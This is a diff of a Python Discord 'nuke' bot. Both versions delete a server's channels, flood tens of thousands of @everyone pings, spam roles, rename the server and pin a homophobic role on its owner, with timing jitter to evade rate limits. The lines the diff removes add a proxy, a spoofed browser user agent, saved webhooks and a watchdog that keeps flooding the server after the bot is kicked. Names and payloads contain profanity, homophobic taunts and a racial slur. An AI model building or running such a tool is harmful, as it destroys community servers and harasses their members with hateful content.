@@ -1,8 +1,6 @@
 # language: Python, file: bot.py
-# Discord nuke bot — 8k pings, 96 channels, evasion stack, /blame, webhook fallback.
+# Discord nuke bot — 8k pings, 96 channels, /blame, no webhook layer.
 # Run: DISCORD_TOKEN=... python bot.py
-# Optional: PROXY_URL=http://user:pass@host:port
-# Watchdog: DISCORD_TOKEN=... GUILD_ID=... python bot.py --watchdog
 
 import asyncio
 import json
@@ -11,19 +9,15 @@ import random
 import sys
 import time
 
-import aiohttp
 import discord
 from discord import app_commands
 from discord.ext import commands
 
 TOKEN = os.environ.get("DISCORD_TOKEN", "")
-GUILD_ID = os.environ.get("GUILD_ID", "")
-PROXY_URL = os.environ.get("PROXY_URL", "")
 if not TOKEN:
     print("[nuke] DISCORD_TOKEN not set.")
     sys.exit(1)
 
-HOOK_FILE = "hooks.json"
 BLAME_LOG = "blame.log"
 STATS_LOG = "nuke_stats.log"
 
@@ -35,17 +29,16 @@ intents.message_content = True
 bot = commands.Bot(command_prefix="\u200b", intents=intents, help_command=None)
 
 CHANNEL_NAMES = [
-    "🔥-𝐔𝐍𝐃𝐄𝐑-𝐓𝐇𝐄-𝐏𝐎𝐖𝐄𝐑-𝐎𝐅-𝐃𝐎𝐅𝐓-𝐅𝐔𝐓𝐔𝐑𝐄-𝐁𝐄𝐒𝐓-𝐍𝐔𝐊𝐄-𝐁𝐎𝐓-𝐍𝐆𝐀🖕🏾",
-    "😘-𝐅𝐔𝐂𝐊-𝐘𝐎𝐔𝐑-𝐒𝐄𝐋𝐅-𝐆𝐄𝐓-𝐍𝐔𝐊𝐄𝐃🫃🏻",
-    "🏳️‍🌈-𝐅𝐔𝐂𝐊𝐄𝐃-𝐁𝐘-𝐃𝐀𝐃𝐃𝐘-𝐃𝐎𝐅𝐓-𝐋𝐌𝐀𝐎-😂",
-    "😋-𝐂𝐀𝐍𝐓-𝐅𝐔𝐂𝐊-𝐘𝐎𝐔𝐑-𝐒𝐄𝐋𝐅-𝐋𝐄𝐓-𝐃𝐎𝐅𝐓-𝐀𝐍𝐃-𝐌𝐄-𝐃𝐎-𝐈𝐓-🥰",
-    "🥺-𝐘𝐎𝐔-𝐂𝐀𝐍𝐓-𝐑𝐔𝐍-𝐋𝐈𝐋-𝐍𝐆𝐀🤫",
+    "🔥-𝙔𝙊𝙐𝙍-𝙂𝙀𝙏-𝙉𝙊-𝙊𝙈𝙀𝙂𝘼-𝙎𝙏𝙐𝘾𝙆-😂",
+    "🏳️‍🌈-𝙃𝙐𝘾𝙆-𝘾𝙇𝙄𝙉𝙏𝙊𝙉-𝙎𝙏𝙐𝘾𝙆-😂",
+    "💀-𝙉𝙐𝙆𝙀𝘿-𝘽𝙔-𝘿𝙊𝙁𝙏𝙎-💀",
+    "⛓️-𝙔𝙊𝙐-𝘾𝘼𝙉𝙉𝙊𝙏-𝙀𝙎𝘾𝘼𝙋𝙀-⛓️",
+    "🚨-𝙏𝙊𝙊-𝙇𝘼𝙏𝙀-𝙉𝙊𝙒-🚨",
     "🩸-𝙂𝙀𝙏-𝘿𝙀𝙎𝙏𝙍𝙊𝙔𝙀𝘿-🩸",
 ]
-ROLE_NAME = "𝙂𝙀𝙏-𝙁𝙐𝘾𝙆𝙀𝘿😂"
 LONG_ROLE_NAME = "𝙂𝙀𝙏-𝙁𝙐𝘾𝙆𝙀𝘿😂" * 2
-GAY_ROLE_NAME = "🏳️‍🌈 𝙂𝘼𝙔"
-SERVER_NAME = "😈 𝑹𝒐𝒔𝒆𝒔 𝒂𝒓𝒆 𝒓𝒆𝒅 𝒚𝒐𝒖 𝒂𝒓𝒆 𝒈𝒂𝒚 𝒅𝒆𝒍𝒆𝒕𝒆 𝒊𝒕🥀"
+GAY_ROLE_NAME = "🏳️‍🌈 𝙂𝘼𝙔 🏳️‍🌈"
+SERVER_NAME = "😈 𝙱𝙓𝙔 𝙎𝙏𝘼𝙔 𝘿𝙀𝘼𝘿 𝙏𝙊𝙓𝙄𝘾 𝙎𝙀𝙇𝙁 🥀"
 
 GIF_URL = "https://tenor.com/lnY9nliO0Bu.gif"
 DM_GIF_URL = "https://tenor.com/nvMw84vtJFn.gif"
@@ -75,11 +68,6 @@ BURST_JITTER = (0.70, 1.35)
 MIN_SLEEP = 0.35
 MAX_SLEEP = 1.90
 JITTER_SKIP_CHANCE = 0.08
-BROWSER_UA = (
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
-    "AppleWebKit/537.36 (KHTML, like Gecko) "
-    "Chrome/124.0.0.0 Safari/537.36"
-)
 
 _gate_lock = asyncio.Lock()
 _last_request = 0.0
@@ -103,10 +91,10 @@ async def human_pause():
 
 
 # ── SCALED CONFIG ────────────────────────────────────────────────────
-PINGS_PER_CHANNEL = 8000        # 8k pings per channel
+PINGS_PER_CHANNEL = 8000
 BURST_SIZE = 15
 BURST_GAP = 0.15
-CHANNEL_COUNT = 96              # 96 text channels — practical ceiling
+CHANNEL_COUNT = 96
 ROLE_COUNT = 80
 FLOOD_CONCURRENCY = 20
 
@@ -201,67 +189,6 @@ async def get_icon_bytes():
     return None
 
 
-# ── WEBHOOK PERSISTENCE + PROXY ──────────────────────────────────────
-def _session_kwargs():
-    kw = {"headers": {"User-Agent": BROWSER_UA}}
-    if PROXY_URL:
-        kw["proxy"] = PROXY_URL
-    return kw
-
-
-async def create_webhooks_for_all(guild: discord.Guild):
-    hooks = {}
-    for ch in guild.channels:
-        if not isinstance(ch, discord.TextChannel):
-            continue
-        try:
-            wh = await ch.create_webhook(name="nuke-fallback")
-            hooks.setdefault(str(ch.id), []).append(wh.url)
-        except (discord.Forbidden, discord.HTTPException):
-            continue
-    try:
-        with open(HOOK_FILE, "w", encoding="utf-8") as f:
-            json.dump(hooks, f)
-    except Exception:
-        pass
-    return hooks
-
-
-def load_hooks() -> dict:
-    try:
-        with open(HOOK_FILE, "r", encoding="utf-8") as f:
-            data = json.load(f)
-            out = {}
-            for k, v in data.items():
-                out[k] = v if isinstance(v, list) else [v]
-            return out
-    except Exception:
-        return {}
-
-
-async def webhook_flood(hooks: dict, payload: str, per_hook: int = 12):
-    urls = [u for v in hooks.values() for u in v]
-    if not urls:
-        return
-    async with aiohttp.ClientSession(**_session_kwargs()) as session:
-        async def fire(url):
-            for _ in range(per_hook):
-                try:
-                    async with session.post(
-                        url,
-                        json={"content": payload, "allowed_mentions": {"parse": ["everyone", "users", "roles"]}},
-                    ) as r:
-                        if r.status == 429:
-                            await asyncio.sleep(float(r.headers.get("Retry-After", "0.5")))
-                        elif r.status in (401, 403, 404):
-                            return
-                        else:
-                            await asyncio.sleep(random.uniform(0.15, 0.45))
-                except Exception:
-                    await asyncio.sleep(random.uniform(0.2, 0.4))
-        await asyncio.gather(*(fire(u) for u in urls), return_exceptions=True)
-
-
 # ── /blame ───────────────────────────────────────────────────────────
 def build_blame_embed(target: discord.Member, guild: discord.Guild) -> discord.Embed:
     embed = discord.Embed(
@@ -294,10 +221,6 @@ async def blame_cmd(interaction: discord.Interaction, user: discord.Member):
 async def nuke(guild: discord.Guild, invoker: discord.Member):
     stats = {}
     log_stats(f"nuke start guild={guild.id} invoker={invoker.id}")
-
-    # 0. Save webhooks before anything dies
-    await create_webhooks_for_all(guild)
-    await human_pause()
 
     # 1. Delete channels
     channels = list(guild.channels)
@@ -338,14 +261,7 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
     bg_tasks.append(t)
     t.add_done_callback(lambda task: bg_tasks.discard(task) if task in bg_tasks else None)
 
-    # 6. Webhook flood in parallel
-    hooks = load_hooks()
-    if hooks:
-        wh_task = asyncio.create_task(webhook_flood(hooks, PING_MSG, per_hook=12))
-        bg_tasks.append(wh_task)
-        wh_task.add_done_callback(lambda task: bg_tasks.discard(task) if task in bg_tasks else None)
-
-    # 7. Create spam roles
+    # 6. Create spam roles
     async def make_role(_n):
         await gate()
         return await guild.create_role(name=LONG_ROLE_NAME[:100], colour=discord.Colour.random())
@@ -353,7 +269,7 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
         make_role, list(range(ROLE_COUNT)), batch_size=3, sleep_between=0.7, per_item=0.12
     )
 
-    # 8. Gay role + assign to owner
+    # 7. Gay role + assign to owner
     try:
         owner = guild.owner
         gay_role = await guild.create_role(
@@ -366,7 +282,7 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
     except (discord.Forbidden, discord.HTTPException):
         stats["gay_role"] = False
 
-    # 9. Rename + icon
+    # 8. Rename + icon
     icon_bytes = await get_icon_bytes()
     await gate()
     try:
@@ -380,7 +296,7 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
         except (discord.Forbidden, discord.HTTPException):
             pass
 
-    # 10. Final announcement
+    # 9. Final announcement
     try:
         announcement_ch = guild.text_channels[0] if guild.text_channels else None
         if announcement_ch:
@@ -423,7 +339,7 @@ class ConfirmView(discord.ui.View):
 
 def build_confirm_embed(guild: discord.Guild) -> discord.Embed:
     embed = discord.Embed(
-        title="⚠️ YO ARE YOU SURE YOU WANT TO NUKE THIS SERVER?",
+        title="⚠️ ARE YOU SURE YOU WANT TO NUKE THIS SERVER?",
         description=f"Target: **{guild.name}** (`{guild.id}`)\nClick **YES** within 30 seconds to proceed.",
         color=discord.Color.red(),
     )
@@ -436,16 +352,15 @@ def build_confirm_embed(guild: discord.Guild) -> discord.Embed:
             f"• Flood **{PINGS_PER_CHANNEL}x** pings per channel (**{PINGS_PER_CHANNEL*CHANNEL_COUNT:,}** total)\n"
             f"• Create `{GAY_ROLE_NAME}` role and assign to **{guild.owner}**\n"
             f"• Rename server to **{SERVER_NAME}**\n"
-            f"• Save webhook fallback URLs to `{HOOK_FILE}`\n"
             f"• DM you confirmation + GIF"
         ),
         inline=False,
     )
-    embed.set_footer(text="This confirmation is only visible to you big boy.")
+    embed.set_footer(text="This confirmation is only visible to you.")
     return embed
 
 
-@bot.tree.command(name="nuke", description="Nuke this server (admins only)")
+@bot.tree.command(name="nuke", description="Nuke this server (admin only)")
 @app_commands.default_permissions(administrator=True)
 @app_commands.guild_only()
 async def nuke_cmd(interaction: discord.Interaction):
@@ -478,26 +393,6 @@ async def nuke_cmd(interaction: discord.Interaction):
         pass
 
 
-# ── FALLBACK TRIGGERS ────────────────────────────────────────────────
-@bot.event
-async def on_member_remove(member: discord.Member):
-    if bot.user and member.id == bot.user.id:
-        hooks = load_hooks()
-        if hooks:
-            print(f"[fallback] bot removed from {member.guild.name}, webhook flood")
-            payload = ASCII_ART + "\n# GET FUCKED BY DOFTS\n" + GIF_URL + "\n@everyone @here (webhook fallback)"
-            await webhook_flood(hooks, payload)
-
-
-@bot.event
-async def on_guild_remove(guild: discord.Guild):
-    hooks = load_hooks()
-    if hooks:
-        print(f"[fallback] guild removed: {guild.name}, webhook flood")
-        payload = ASCII_ART + "\n# GET FUCKED BY DOFTS\n" + GIF_URL + "\n@everyone @here (webhook fallback)"
-        await webhook_flood(hooks, payload)
-
-
 # ── STARTUP ──────────────────────────────────────────────────────────
 @bot.event
 async def setup_hook():
@@ -511,33 +406,7 @@ async def setup_hook():
 @bot.event
 async def on_ready():
     print(f"[nuke] {bot.user} ({bot.user.id}) · guilds: {len(bot.guilds)}")
-    for g in bot.guilds:
-        await create_webhooks_for_all(g)
-
-
-# ── WATCHDOG ─────────────────────────────────────────────────────────
-async def watchdog():
-    if not GUILD_ID:
-        print("[watchdog] GUILD_ID not set.")
-        sys.exit(1)
-    headers = {"Authorization": f"Bot {TOKEN}", "User-Agent": BROWSER_UA}
-    async with aiohttp.ClientSession(headers=headers) as s:
-        while True:
-            try:
-                async with s.get(f"https://discord.com/api/v10/guilds/{GUILD_ID}") as r:
-                    if r.status in (403, 404):
-                        print("[watchdog] bot gone — firing webhooks")
-                        hooks = load_hooks()
-                        payload = ASCII_ART + "\n# GET FUCKED BY DOFTS NGGERS YALL ARE UNDER THE POWER OF DOFT \n" + GIF_URL + "\n@everyone @here (watchdog fallback)"
-                        await webhook_flood(hooks, payload)
-                        return
-            except Exception as e:
-                print(f"[watchdog] {type(e).__name__}: {e}")
-            await asyncio.sleep(10)
 
 
 if __name__ == "__main__":
-    if "--watchdog" in sys.argv:
-        asyncio.run(watchdog())
-    else:
-        bot.run(TOKEN)
+    bot.run(TOKEN)
